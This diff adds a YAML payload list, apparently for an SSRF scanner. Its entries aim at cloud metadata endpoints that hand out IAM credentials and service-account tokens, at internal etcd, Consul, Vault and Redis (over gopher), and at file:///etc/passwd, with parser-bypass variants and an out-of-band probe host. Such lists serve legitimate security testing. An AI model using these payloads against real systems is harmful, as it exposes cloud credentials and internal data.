@@ -1,0 +1,85 @@
+surface: ssrf
+version: 1
+entries:
+  - id: ssrf-aws-imdsv1-creds
+    payload: "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+    context: url
+    tags: [metadata, aws, high-signal]
+    risk: read
+    expected: AccessKeyId
+  - id: ssrf-ecs-task-creds
+    payload: "http://169.254.170.2/v2/credentials"
+    context: url
+    tags: [metadata, aws, ecs]
+    risk: read
+    expected: AccessKeyId
+  - id: ssrf-gcp-token
+    payload: "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+    context: url
+    tags: [metadata, gcp, token]
+    risk: read
+    expected: access_token
+  - id: ssrf-azure-imds
+    payload: "http://169.254.169.254/metadata/instance?api-version=2021-02-01"
+    context: url
+    tags: [metadata, azure]
+    risk: read
+    expected: azEnvironment
+  - id: ssrf-etcd
+    payload: "http://127.0.0.1:2379/version"
+    context: url
+    tags: [internal, etcd]
+    risk: read
+    expected: etcdserver
+  - id: ssrf-consul
+    payload: "http://127.0.0.1:8500/v1/agent/self"
+    context: url
+    tags: [internal, consul]
+    risk: read
+  - id: ssrf-vault
+    payload: "http://127.0.0.1:8200/v1/sys/health"
+    context: url
+    tags: [internal, vault]
+    risk: read
+  - id: ssrf-ipv4-decimal
+    payload: "http://2130706433/"
+    context: url
+    tags: [parser-bypass, ipv4]
+    risk: read
+  - id: ssrf-ipv6-mapped
+    payload: "http://[::ffff:127.0.0.1]/"
+    context: url
+    tags: [parser-bypass, ipv6]
+    risk: read
+  - id: ssrf-userinfo-confusion
+    payload: "http://127.0.0.1@evil.invalid/"
+    context: url
+    tags: [parser-bypass]
+    risk: read
+  - id: ssrf-nip-io
+    payload: "http://127.0.0.1.nip.io/"
+    context: url
+    tags: [parser-bypass, dns]
+    risk: read
+  - id: ssrf-sslip-io
+    payload: "http://127.0.0.1.sslip.io/"
+    context: url
+    tags: [parser-bypass, dns]
+    risk: read
+  - id: ssrf-oob
+    payload: "http://OOB_DOMAIN/webhook-probe"
+    context: url
+    tags: [oob]
+    risk: oob
+    notes: Replace OOB_DOMAIN with a per-probe interactsh token.
+  - id: ssrf-gopher
+    payload: "gopher://127.0.0.1:6379/_INFO"
+    context: url
+    tags: [protocol, gopher, aggressive]
+    risk: read
+  - id: ssrf-file
+    payload: "file:///etc/passwd"
+    context: url
+    tags: [protocol, file, aggressive]
+    risk: read
+    expected: "root:"
